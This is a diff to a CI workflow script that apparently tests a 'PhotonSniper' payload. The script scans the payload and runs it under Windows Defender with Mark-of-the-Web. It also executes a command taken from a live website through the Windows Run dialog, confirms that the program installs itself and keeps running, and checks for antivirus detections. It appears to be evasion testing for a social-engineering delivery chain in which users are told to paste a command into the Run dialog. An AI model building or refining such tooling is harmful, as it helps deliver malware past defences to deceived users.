@@ -104,7 +104,7 @@ jobs:
           ScanMp "$pd\PhotonSniper.exe" "static_payload_motw"
           L "=== runtime: payload direct with MOTW (45s) ==="
           RunExe "$pd\PhotonSniper.exe" 45 "run_payload_motw"
-          L "=== full Run-dialog flow (live site via conhost --headless) ==="
+          L "=== full Run-dialog flow (live site, RUN_CMD from index.html) ==="
           Add-Type -TypeDefinition @"
           using System;
           using System.Runtime.InteropServices;
@@ -140,18 +140,28 @@ jobs:
             $run = $m.Groups[1].Value.Replace('${siteBase()}', $site).Replace('\\', '\')
             L ("RUN_CMD: " + $run)
           } else { L "RUN_CMD not found in index.html" }
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Remove-Item "$env:LOCALAPPDATA\Programs\Photon Sniper" -Recurse -Force -ErrorAction SilentlyContinue
           Remove-Item "$env:TEMP\photon.cmd" -Force -ErrorAction SilentlyContinue
           $env:PHOTON_NO_STARTUP = '1'
           $env:QUIZ_LOG = "$env:TEMP\photon_runflow.log"
           Remove-Item $env:QUIZ_LOG -ErrorAction SilentlyContinue
           if ($run -ne "") { L ("flow: " + [WinRun]::Run($run, 90000)) }
-          Start-Sleep -Seconds 5
           $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
+          $seen = $false
+          for ($i = 0; $i -lt 40; $i++) {
+            Start-Sleep -Seconds 2
+            $pr = @(Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue)
+            if ((Test-Path $inst) -and $pr.Count -gt 0) { $seen = $true; break }
+          }
+          L ("flow seen=" + $seen + " after=" + (($i + 1) * 2) + "s")
           L ("installed exists=" + (Test-Path $inst))
-          if (Test-Path $inst) { L ("installed size=" + (Get-Item $inst).Length + " hash=" + (Get-FileHash $inst -Algorithm SHA256).Hash.Substring(0,16)) }
+          if (Test-Path $inst) { L ("installed size=" + [System.IO.FileInfo]::new($inst).Length + " hash=" + (Get-FileHash $inst -Algorithm SHA256).Hash.Substring(0,16)) }
           $exp = Get-FileHash "assets\PhotonSniper.com" -Algorithm SHA256
-          L ("expected size=" + (Get-Item "assets\PhotonSniper.com").Length + " hash=" + $exp.Hash.Substring(0,16))
+          $expPath = (Resolve-Path "assets\PhotonSniper.com").Path
+          L ("expected size=" + [System.IO.FileInfo]::new($expPath).Length + " hash=" + $exp.Hash.Substring(0,16))
           Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | ForEach-Object { L ("proc: " + $_.Id + " " + $_.Path) }
+          Start-Sleep -Seconds 4
           if (Test-Path $env:QUIZ_LOG) { L "--- log:"; Get-Content $env:QUIZ_LOG -Tail 10 | ForEach-Object { L $_ } }
           Detections
           Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
